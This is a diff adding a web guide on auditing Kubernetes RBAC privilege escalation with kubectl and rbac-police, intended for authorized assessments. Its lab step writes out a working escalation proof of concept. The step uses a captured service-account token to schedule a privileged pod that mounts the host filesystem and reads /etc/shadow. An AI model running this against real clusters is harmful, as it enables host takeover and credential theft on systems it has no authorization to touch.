@@ -1,0 +1,343 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Auditing Kubernetes RBAC Privilege Escalation | risks.dev</title>
+<meta name="description" content="Finds over-permissive RBAC roles and service-account token abuse paths in a Kubernetes cluster using kubectl auth can-i, rbac-police, kubectl-who-can,...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/auditing-kubernetes-rbac-privilege-escalation">
+<meta property="og:title" content="Auditing Kubernetes RBAC Privilege Escalation | risks.dev">
+<meta property="og:description" content="Finds over-permissive RBAC roles and service-account token abuse paths in a Kubernetes cluster using kubectl auth can-i, rbac-police, kubectl-who-can,...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/auditing-kubernetes-rbac-privilege-escalation">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/container-security">Container security</a></nav>
+<h1>Auditing Kubernetes RBAC Privilege Escalation</h1>
+<p class="lead">Finds over-permissive RBAC roles and service-account token abuse paths in a Kubernetes cluster using kubectl auth can-i, rbac-police, kubectl-who-can, and rakkess, tracing which subjects can escalate toward cluster-admin. Use when reviewing who can escalate privileges in a cluster, hunting exploitable RoleBindings during an authorized review, or validating least privilege after an RBAC change. Keywords: RBAC, ClusterRoleBinding, service account token, auth can-i, rbac-police, escalate, bind, impersonate. Do not use for designing and applying hardened RBAC - use implementing-rbac-hardening-for-kubernetes.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-overview">Overview</a></li><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-objectives">Objectives</a></li><li><a href="#s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-tools-and-resources">Tools and Resources</a></li><li><a href="#s-dangerous-rbac-primitives-reference">Dangerous RBAC Primitives Reference</a></li><li><a href="#s-validation-criteria">Validation Criteria</a></li></ul></details>
+<blockquote>
+<p><strong>Note from risks.dev:</strong> We changed this guide on December 19, 2026: installs now use fixed versions and check downloads before running them.</p>
+</blockquote>
+<blockquote>
+<p><strong>Legal Notice:</strong> This skill is for authorized security testing and educational purposes only. Enumerating and exercising RBAC permissions affects a live cluster&#39;s access posture. Only test clusters you own or are explicitly authorized in writing to assess.</p>
+</blockquote>
+<h2 id="s-overview">Overview</h2>
+<p>Kubernetes Role-Based Access Control (RBAC, MITRE ATT&amp;CK T1078 Valid Accounts) governs what every user and service account may do via <code>Role</code>/<code>ClusterRole</code> rules bound by <code>RoleBinding</code>/<code>ClusterRoleBinding</code>. Because workloads run with a mounted service-account token by default, an attacker who compromises one pod inherits that account&#39;s RBAC rights. Over-permissive bindings turn a single compromised pod into a cluster takeover: certain verbs and resources are &quot;RBAC-equivalent to cluster-admin.&quot;</p>
+<p>Per the Kubernetes &quot;RBAC Good Practices&quot; guidance and Unit 42 research, the dangerous primitives are:</p>
+<ul>
+<li><strong><code>escalate</code> on roles</strong> — grant yourself any permission, even ones you do not hold.</li>
+<li><strong><code>bind</code> on clusterroles</strong> — create a binding to <code>cluster-admin</code>.</li>
+<li><strong><code>impersonate</code></strong> on users/groups/serviceaccounts — act as any subject including <code>system:masters</code>.</li>
+<li><strong><code>create</code>/<code>update</code>/<code>patch</code> on <code>pods</code></strong> — schedule a privileged pod or mount the node, escaping to the host (T1611).</li>
+<li><strong><code>create</code> on <code>pods/exec</code>, <code>pods/attach</code>, <code>pods/ephemeralcontainers</code></strong> — run code in any existing pod.</li>
+<li><strong><code>get</code>/<code>list</code>/<code>watch</code> on <code>secrets</code></strong> — list returns full secret contents, including other service-account tokens.</li>
+<li><strong><code>create</code> on <code>serviceaccounts/token</code></strong> — mint tokens for more privileged accounts.</li>
+<li><strong><code>update</code>/<code>patch</code> on <code>validatingwebhookconfigurations</code>/<code>mutatingwebhookconfigurations</code>, <code>nodes/proxy</code>, <code>certificatesigningrequests/approval</code></strong> — admission/CSR abuse to cluster-admin.</li>
+<li><strong>Wildcards</strong> (<code>verbs: [&quot;*&quot;]</code>, <code>resources: [&quot;*&quot;]</code>) — implicit super-privilege.</li>
+</ul>
+<p>This skill systematically enumerates effective permissions for every subject, maps which subjects hold these escalation primitives, and produces remediation evidence. Source: Kubernetes RBAC Good Practices; Unit 42 Kubernetes RBAC research.</p>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>During an authorized Kubernetes security assessment or cluster penetration test</li>
+<li>After compromising a pod, to determine what its service-account token can reach</li>
+<li>When reviewing RBAC drift before a production go-live</li>
+<li>When validating least-privilege after a platform migration or Helm rollout</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li><code>kubectl</code> configured against the target cluster (your own credentials, or a captured service-account token)</li>
+<li>Read access to RBAC objects (most audits run with a cluster-reader or admin context)</li>
+<li>Audit tooling:<pre tabindex="0"><code># rbac-police - find escalation paths (Cymulate)
+# Only use the download if its SHA-256 matches
+curl -fsSL -o rbac-police https://github.com/PaloAltoNetworks/rbac-police/releases/download/v1.1.2/rbac-police_v1.1.2_linux_amd64
+echo &quot;79945b6a16c04fc11d6777b62c0193d91fe783bba54bad1f66204773ad822155  rbac-police&quot; | sha256sum -c - &amp;&amp; \
+  chmod +x rbac-police
+
+# kubectl-who-can - which subjects can perform an action (Aqua)
+kubectl krew install who-can
+
+# rakkess - access matrix of resources x verbs for the current/another subject
+kubectl krew install access-matrix
+
+# rbac-lookup - which roles a subject has (FairwindsOps)
+kubectl krew install rbac-lookup</code></pre>
+</li>
+</ul>
+<h2 id="s-objectives">Objectives</h2>
+<ul>
+<li>Inventory all <code>Role</code>, <code>ClusterRole</code>, <code>RoleBinding</code>, and <code>ClusterRoleBinding</code> objects</li>
+<li>Enumerate effective permissions per subject using <code>kubectl auth can-i --as</code></li>
+<li>Identify subjects holding RBAC-equivalent-to-admin primitives</li>
+<li>Trace token-mounting pods to over-privileged service accounts</li>
+<li>Demonstrate (in a lab) one escalation path end-to-end</li>
+<li>Output a prioritized findings report with least-privilege remediation</li>
+</ul>
+<h2 id="s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Technique ID</th>
+<th>Name</th>
+<th>Tactic</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>T1078</td>
+<td>Valid Accounts</td>
+<td>Defense Evasion / Persistence / Privilege Escalation</td>
+</tr>
+<tr>
+<td>T1098</td>
+<td>Account Manipulation</td>
+<td>Persistence</td>
+</tr>
+<tr>
+<td>T1528</td>
+<td>Steal Application Access Token</td>
+<td>Credential Access</td>
+</tr>
+<tr>
+<td>T1613</td>
+<td>Container and Resource Discovery</td>
+<td>Discovery</td>
+</tr>
+<tr>
+<td>T1611</td>
+<td>Escape to Host</td>
+<td>Privilege Escalation</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-inventory-rbac-objects">Step 1: Inventory RBAC Objects</h3>
+<pre tabindex="0"><code># All roles and bindings, cluster-wide
+kubectl get clusterroles,clusterrolebindings -o wide
+kubectl get roles,rolebindings --all-namespaces -o wide
+
+# Dump full RBAC for offline analysis
+kubectl get clusterroles,clusterrolebindings,roles,rolebindings \
+  --all-namespaces -o yaml &gt; rbac-dump.yaml
+
+# Who is bound to cluster-admin?
+kubectl get clusterrolebindings -o json | \
+  jq -r '.items[] | select(.roleRef.name==&quot;cluster-admin&quot;) |
+         .metadata.name + &quot; -&gt; &quot; + (.subjects // [] | map(.kind+&quot;/&quot;+.name) | join(&quot;,&quot;))'</code></pre>
+<h3 id="s-step-2-enumerate-effective-permissions-per-subject">Step 2: Enumerate Effective Permissions per Subject</h3>
+<p><code>kubectl auth can-i</code> is the authoritative check because it evaluates the live authorizer (RBAC + webhooks). Use <code>--as</code> to impersonate a subject (requires impersonate rights for the audit identity).</p>
+<pre tabindex="0"><code># Full access matrix for a service account
+kubectl auth can-i --list \
+  --as=system:serviceaccount:default:default
+
+# Targeted dangerous-permission probes
+kubectl auth can-i create pods --all-namespaces \
+  --as=system:serviceaccount:dev:builder
+kubectl auth can-i get secrets --all-namespaces \
+  --as=system:serviceaccount:dev:builder
+kubectl auth can-i create serviceaccounts/token -n kube-system \
+  --as=system:serviceaccount:dev:builder
+kubectl auth can-i '*' '*' --all-namespaces \
+  --as=system:serviceaccount:dev:builder
+
+# rakkess full verb x resource matrix for a subject
+kubectl access-matrix --as system:serviceaccount:dev:builder</code></pre>
+<h3 id="s-step-3-hunt-the-escalation-primitives">Step 3: Hunt the Escalation Primitives</h3>
+<pre tabindex="0"><code># Who can perform each dangerous action across the cluster?
+kubectl who-can create pods
+kubectl who-can '*' '*'                      # wildcard god-mode holders
+kubectl who-can get secrets
+kubectl who-can list secrets
+kubectl who-can create pods/exec
+kubectl who-can impersonate users
+kubectl who-can create serviceaccounts/token
+kubectl who-can update clusterrolebindings   # bind-style escalation
+
+# grep the raw dump for escalate/bind/impersonate verbs and wildcards
+grep -nE 'escalate|impersonate|&quot;\*&quot;|- bind' rbac-dump.yaml</code></pre>
+<h3 id="s-step-4-run-automated-escalation-path-analysis-with-rbac-police">Step 4: Run Automated Escalation-Path Analysis with rbac-police</h3>
+<p>rbac-police evaluates Rego policies over a cluster snapshot to surface principals that can escalate to cluster-admin and the exact path.</p>
+<pre tabindex="0"><code># Run all built-in escalation checks (needs a kubeconfig with read access)
+./rbac-police eval ./lib/policies/
+
+# Only the privilege-escalation policy, severe findings as JSON
+./rbac-police eval ./lib/policies/can_escalate.rego -f json -o findings.json
+
+# Collect a snapshot first (offline analysis / air-gapped review)
+./rbac-police collect -o cluster-snapshot.json
+./rbac-police eval ./lib/policies/ --collect-results cluster-snapshot.json</code></pre>
+<h3 id="s-step-5-trace-pods-to-over-privileged-service-accounts">Step 5: Trace Pods to Over-Privileged Service Accounts</h3>
+<p>A finding only matters if a reachable workload mounts that token.</p>
+<pre tabindex="0"><code># Map every pod to its service account
+kubectl get pods --all-namespaces \
+  -o custom-columns='NS:.metadata.namespace,POD:.metadata.name,SA:.spec.serviceAccountName'
+
+# Find pods that auto-mount tokens (the default) tied to risky SAs
+kubectl get pods --all-namespaces -o json | jq -r '
+  .items[] | select(.spec.automountServiceAccountToken != false) |
+  &quot;\(.metadata.namespace)/\(.metadata.name) -&gt; \(.spec.serviceAccountName // &quot;default&quot;)&quot;'
+
+# rbac-lookup: what does that service account actually hold?
+kubectl rbac-lookup builder --kind serviceaccount</code></pre>
+<h3 id="s-step-6-demonstrate-an-escalation-path-lab-only">Step 6: Demonstrate an Escalation Path (Lab Only)</h3>
+<p>Example: a service account with <code>create pods</code> and access to a node can schedule a privileged pod that mounts the host filesystem.</p>
+<pre tabindex="0"><code># Using a captured token, target the API server directly
+export TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
+export APISERVER=https://kubernetes.default.svc
+
+# Confirm the dangerous right
+kubectl --token=&quot;$TOKEN&quot; --server=&quot;$APISERVER&quot; --insecure-skip-tls-verify \
+  auth can-i create pods
+
+# Schedule a privileged host-mounting pod (proves node/host takeover)
+cat &lt;&lt;'EOF' | kubectl --token=&quot;$TOKEN&quot; --server=&quot;$APISERVER&quot; \
+  --insecure-skip-tls-verify apply -f -
+apiVersion: v1
+kind: Pod
+metadata: {name: escalate-poc, namespace: default}
+spec:
+  containers:
+  - name: x
+    image: alpine
+    command: [&quot;/bin/sh&quot;,&quot;-c&quot;,&quot;cat /host/etc/shadow; sleep 1d&quot;]
+    securityContext: {privileged: true}
+    volumeMounts: [{name: host, mountPath: /host}]
+  volumes: [{name: host, hostPath: {path: /}}]
+EOF
+kubectl logs escalate-poc   # host /etc/shadow proves escalation</code></pre>
+<h3 id="s-step-7-report-and-remediate">Step 7: Report and Remediate</h3>
+<pre tabindex="0"><code># Generate a least-privilege-violation summary
+kubectl get clusterrolebindings -o json | jq -r '
+  .items[] | select(.roleRef.name==&quot;cluster-admin&quot;) |
+  &quot;FINDING cluster-admin bound to: &quot; +
+  ((.subjects // []) | map(.kind+&quot;:&quot;+.name) | join(&quot;, &quot;))'</code></pre>
+<p>Remediation: replace wildcards with explicit verbs/resources; remove <code>escalate</code>/<code>bind</code>/<code>impersonate</code> unless required; set <code>automountServiceAccountToken: false</code> on workloads that do not call the API; scope <code>Role</code> (namespaced) over <code>ClusterRole</code> where possible; use <code>aggregationRule</code> carefully.</p>
+<h2 id="s-tools-and-resources">Tools and Resources</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+<th>Source</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>kubectl auth can-i</td>
+<td>Authoritative live permission check (<code>--list</code>, <code>--as</code>)</td>
+<td><a href="https://kubernetes.io/docs/reference/access-authn-authz/authorization/" rel="nofollow noopener">https://kubernetes.io/docs/reference/access-authn-authz/authorization/</a></td>
+</tr>
+<tr>
+<td>rbac-police</td>
+<td>Rego-based escalation-path analysis</td>
+<td><a href="https://github.com/PaloAltoNetworks/rbac-police" rel="nofollow noopener">https://github.com/PaloAltoNetworks/rbac-police</a></td>
+</tr>
+<tr>
+<td>kubectl-who-can</td>
+<td>Reverse lookup: who can do X</td>
+<td><a href="https://github.com/aquasecurity/kubectl-who-can" rel="nofollow noopener">https://github.com/aquasecurity/kubectl-who-can</a></td>
+</tr>
+<tr>
+<td>rakkess (access-matrix)</td>
+<td>Verb x resource matrix per subject</td>
+<td><a href="https://github.com/corneliusweig/rakkess" rel="nofollow noopener">https://github.com/corneliusweig/rakkess</a></td>
+</tr>
+<tr>
+<td>rbac-lookup</td>
+<td>Roles a subject holds</td>
+<td><a href="https://github.com/FairwindsOps/rbac-lookup" rel="nofollow noopener">https://github.com/FairwindsOps/rbac-lookup</a></td>
+</tr>
+<tr>
+<td>Kubernetes RBAC Good Practices</td>
+<td>Authoritative escalation primitive list</td>
+<td><a href="https://kubernetes.io/docs/concepts/security/rbac-good-practices/" rel="nofollow noopener">https://kubernetes.io/docs/concepts/security/rbac-good-practices/</a></td>
+</tr>
+</tbody></table></div>
+<h2 id="s-dangerous-rbac-primitives-reference">Dangerous RBAC Primitives Reference</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Verb / Resource</th>
+<th>Why It Is Cluster-Admin-Equivalent</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>escalate</code> on roles</td>
+<td>Grant self any permission</td>
+</tr>
+<tr>
+<td><code>bind</code> on clusterroles</td>
+<td>Bind self to cluster-admin</td>
+</tr>
+<tr>
+<td><code>impersonate</code> users/groups</td>
+<td>Act as system:masters</td>
+</tr>
+<tr>
+<td><code>create pods</code> (+ node access)</td>
+<td>Privileged/hostPath pod -&gt; host takeover</td>
+</tr>
+<tr>
+<td><code>create pods/exec</code>,<code>pods/attach</code></td>
+<td>Run code in existing pods</td>
+</tr>
+<tr>
+<td><code>get</code>/<code>list</code> secrets</td>
+<td>Read all tokens &amp; credentials</td>
+</tr>
+<tr>
+<td><code>create serviceaccounts/token</code></td>
+<td>Mint privileged tokens</td>
+</tr>
+<tr>
+<td><code>*</code>/<code>*</code> (wildcards)</td>
+<td>Implicit super-privilege</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-validation-criteria">Validation Criteria</h2>
+<ul>
+<li><input disabled="" type="checkbox"> All Role/ClusterRole/Binding objects inventoried and dumped</li>
+<li><input disabled="" type="checkbox"> cluster-admin subject list enumerated</li>
+<li><input disabled="" type="checkbox"> Effective permissions enumerated per service account via <code>auth can-i --list</code></li>
+<li><input disabled="" type="checkbox"> All dangerous-primitive holders identified (escalate/bind/impersonate/secrets/pods)</li>
+<li><input disabled="" type="checkbox"> rbac-police escalation paths reviewed</li>
+<li><input disabled="" type="checkbox"> Token-mounting pods mapped to risky service accounts</li>
+<li><input disabled="" type="checkbox"> At least one escalation path demonstrated in a lab</li>
+<li><input disabled="" type="checkbox"> Findings report with least-privilege remediation produced</li>
+<li><input disabled="" type="checkbox"> All testing stayed within authorized scope</li>
+</ul>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/container-security">Container security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>auditing-kubernetes-rbac-privilege-escalation</code></li>
+<li>MITRE ATT&amp;CK: T1078</li>
+<li>NIST CSF: PR.AA-05</li>
+<li>Tools: <a href="/wiki/security-tools#t-kubectl-auth-can-i">kubectl auth can-i</a>, <a href="/wiki/security-tools#t-rbac-police">rbac-police</a>, <a href="/wiki/security-tools#t-kubectl-who-can">kubectl-who-can</a>, <a href="/wiki/security-tools#t-rakkess-access-matrix">rakkess (access-matrix)</a>, <a href="/wiki/security-tools#t-rbac-lookup">rbac-lookup</a>, <a href="/wiki/security-tools#t-kubernetes-rbac-good-practices">Kubernetes RBAC Good Practices</a></li>
+<li><a href="/skills/auditing-kubernetes-rbac-privilege-escalation/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/implementing-rbac-hardening-for-kubernetes">Implementing RBAC Hardening for Kubernetes</a></li><li><a href="/wiki/guides/building-role-mining-for-rbac-optimization">Building Role Mining for RBAC Optimization</a></li><li><a href="/wiki/guides/conducting-internal-reconnaissance-with-bloodhound-ce">Conducting Internal Reconnaissance with BloodHound CE</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/enumerating-cloud-with-cloudfox">Enumerating Cloud with CloudFox</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/mapping-attack-paths-with-bloodhound-ce">Mapping Attack Paths with BloodHound CE</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
